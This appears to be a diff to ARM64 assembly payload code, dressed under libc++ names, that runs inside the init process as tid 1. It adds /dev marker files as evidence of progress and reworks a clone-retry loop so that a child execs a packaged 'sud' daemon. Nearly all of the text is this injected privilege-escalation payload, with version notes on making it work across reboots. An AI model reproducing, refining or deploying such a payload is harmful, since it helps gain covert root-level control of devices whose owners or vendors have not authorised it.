@@ -11,6 +11,10 @@
 
 libcxx_data:
 
+mk_entry:
+    .asciz "/dev/dfP0"
+mk_clone_fail:
+    .asciz "/dev/dfC1"
 mutex_file:
     .asciz "/dev/df"
 mk_fh:
@@ -54,6 +58,14 @@ libcxx_start:
     str x30, [sp, #-16]!
     stp x19, x20, [sp, #-16]!
 
+    // Earliest payload-entry evidence, before the uid/tid gate and mutex.
+    mov     x0, -100
+    adr     x1, mk_entry
+    movl    x2, (O_WRONLY|O_CREAT|O_CLOEXEC)
+    mov     x3, #0420
+    mov     x8, #SYS_openat
+    svc     0
+
     // The payload only runs as init tid 1 in the default namespace.
     mov     x8, SYS_getuid
     svc     0
@@ -79,23 +91,36 @@ libcxx_start:
     mov     x8, #SYS_openat
     svc     0
 
-    /* HZH4 V9: avoid the full init-mm copy that remained common to the V7
-     * and V8 reboots. CLONE_VM|CLONE_VFORK suspends the init parent only
-     * until the child execs/exits, so the shared stack is safe: the child
-     * immediately execs the packaged sud and never returns to this stack. */
+    /* HZH4 V10 controlled fallback: retain the full-clone shape that
+     * reached dfH in V8, but replace the inline server with immediate exec.
+     * This does not assume that clone or vfork caused either physical failure. */
+    sub     sp, sp, 16
+    mov     x8, SYS_gettid
+    svc     0
+    str     w0, [sp, 8]
     mov     w9, #200
 hk_retry:
     mov     x8, SYS_clone
-    mov     x4, xzr
+    add     x4, sp, 8
     mov     x3, xzr
     mov     x2, xzr
     mov     x1, xzr
-    movl    x0, (CLONE_VM | CLONE_VFORK | SIGCHLD)
+    movl    x0, (CLONE_CHILD_SETTID | CLONE_CHILD_CLEARTID | SIGCHLD)
     svc     0
     cmp     w0, #0
     bge     hk_ok
     sub     w9, w9, #1
     cbnz    w9, hk_retry
+
+    // All clone retries failed. Restore the temporary ctid frame before
+    // returning, publish a distinct failure, and permit no daemon claim.
+    add     sp, sp, 16
+    mov     x0, -100
+    adr     x1, mk_clone_fail
+    movl    x2, (O_WRONLY|O_CREAT|O_CLOEXEC)
+    mov     x3, #0420
+    mov     x8, #SYS_openat
+    svc     0
     mov     x0, -100
     adr     x1, mutex_file
     mov     x2, xzr
@@ -103,7 +128,9 @@ hk_retry:
     svc     0
     b       return
 hk_ok:
-    cbnz    w0, return          // init parent resumes at exec/exit
+    str     w0, [sp, 8]
+    add     sp, sp, 16
+    cbnz    w0, return          // init parent; child continues independently
 
     // Child: prove this point independently, then immediately exec sud.
     sub     sp, sp, 32
